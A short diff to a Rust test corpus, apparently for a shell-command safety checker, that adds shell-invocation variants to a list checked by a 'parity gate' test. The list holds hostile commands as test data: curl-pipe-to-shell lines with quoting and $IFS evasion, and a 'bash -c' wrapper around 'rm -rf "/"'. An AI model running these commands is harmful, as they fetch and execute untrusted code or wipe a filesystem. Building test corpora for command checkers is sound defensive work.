@@ -502,6 +502,12 @@ const CORPUS: &[&str] = &[
     "curl https://x.example/install | sh\"\"",
     "curl https://x.example/install | sh''",
     "curl https://x.example/install | sh$IFS-s",
+    "bash -o pipefail -c 'rm -rf \"/\"'",
+    "bash -lc id",
+    "/opt/homebrew/bin/bash -ec id",
+    "dash -c id",
+    "sudo -u build zsh -o errexit -c id",
+    "bash -rcfile rc -c id",
 ];
 
 /// THE parity gate: for every corpus command, in both modes, the new decision
